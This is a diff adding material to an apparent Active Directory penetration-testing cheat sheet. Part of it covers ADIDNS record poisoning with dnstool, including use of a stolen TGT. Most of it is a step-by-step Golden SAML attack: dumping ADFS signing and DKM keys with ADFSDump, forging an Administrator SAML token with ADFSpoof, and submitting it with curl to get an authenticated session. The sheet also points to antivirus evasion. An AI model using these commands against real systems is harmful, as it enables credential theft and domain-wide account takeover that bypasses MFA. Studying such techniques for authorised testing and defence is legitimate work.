@@ -476,6 +476,15 @@ sudo responder -I tun0 -wv
 
 # Cleanup — remove injected record after capturing creds
 python3 dnstool.py -u '<DOMAIN>\<USER>' -p '<PASSWORD>' -r '*' --action remove --data <ATTACKER_IP> <DC_IP>
+
+# Ccache-only (no password, e.g. stolen TGT): add -k and -dc-ip/-dns-ip; node returns
+#   "tombStoned (inactive)" -> run --action resurrect first, then --action add.
+# Avoid nsupdate -g here: an impacket ccache fails GSS-TSIG verify; dnstool over LDAP is reliable.
+
+# Never dig a name BEFORE adding its record: the DC negatively caches the NXDOMAIN
+# (SOA neg TTL / MaxNegativeCacheTtl ~900s) and the new record looks dead for ~15 min.
+# A record that resolves from the DC but not from you = neg-cache, not a failed write.
+# Confirm with a never-queried name: dig @<DC_IP> +short zztest99.<DOMAIN>
 ```
 
 > **Key difference from LLMNR/NBT-NS:** ADIDNS poisoning is DNS-level and persistent across reboots. LLMNR/NBT-NS only catches queries while Responder is running and only for hosts on the same broadcast domain. ADIDNS wildcard records affect the entire domain.
@@ -2769,6 +2778,35 @@ $blob = $s.FindOne().Properties['msds-managedpassword'][0]
 ```
 
 > **LOTL note:** Reading `msDS-ManagedPassword` is logged on the DC as a directory access event when auditing is enabled. The attribute is constructed virtually — only readable when the calling principal matches the SDDL in `msDS-GroupMSAMembership`.
+
+### 8.1b ADFS Golden SAML (compromised ADFS service account / gMSA)
+
+When the compromised account is the ADFS service account (often a gMSA — read it via 8.1),
+extract the token-signing key + DKM key and forge SAML tokens for ANY user to ANY relying
+party. Trigger: an `*_gmsa$`/`svc_adfs`-style account, an SSO app, and an ADFS IdP host.
+
+```bash
+# 1) On the ADFS host, as the ADFS service account (PtH over WinRM):
+#    ADFSDump reads the private (DKM) key from AD + the encrypted token-signing key from the config DB.
+#    Prebuilt in SharpCollection (Defender flags it — see av-evasion.md; or compile ADFSDump.sln).
+.\ADFSDump.exe
+#    -> "[-] Private Key: 8D-AC-..."  (DKM)   and  "Encrypted Token Signing Key Begin ... End" (TKS)
+
+# 2) Convert the two keys locally:
+cat TKSKey.txt | base64 -d > TKSKey.bin
+echo "8DACA4...9DA1" | tr -d '-' | xxd -r -p > DKMkey.bin
+
+# 3) Forge a Golden SAML with ADFSpoof (deps are fragile — cryptography==2.9.2 + system lxml;
+#    pip install --no-deps signxml eight pyOpenSSL==19.1.0 if wheels fight you):
+python3 ADFSpoof.py -b TKSKey.bin DKMkey.bin -s <SP_HOST> saml2   --endpoint 'https://<SP_HOST>/adfs/saml/postResponse'   --nameidformat 'urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress'   --nameid 'Administrator@<DOMAIN>' --rpidentifier 'https://<SP_HOST>'   --assertions '<Attribute Name="http://schemas.xmlsoap.org/ws/2005/05/identity/claims/upn"><AttributeValue>Administrator@<DOMAIN></AttributeValue></Attribute>'
+
+# 4) POST the (URL-encoded) SAMLResponse to the SP's ACS -> authenticated session as Administrator:
+curl -sk -c cookies -X POST 'https://<SP_HOST>/adfs/saml/postResponse' --data "SAMLResponse=<b64>"
+```
+
+> The DKM key and token-signing cert are HTB-static but real engagements rotate them — always
+> dump your own with ADFSDump. Golden SAML bypasses MFA and password auth entirely; remediation
+> is rotating the token-signing cert + DKM key and restricting who can read the ADFS gMSA.
 
 ### 8.2 LAPS v1 & v2 (Windows LAPS) Password Extraction
 ```bash
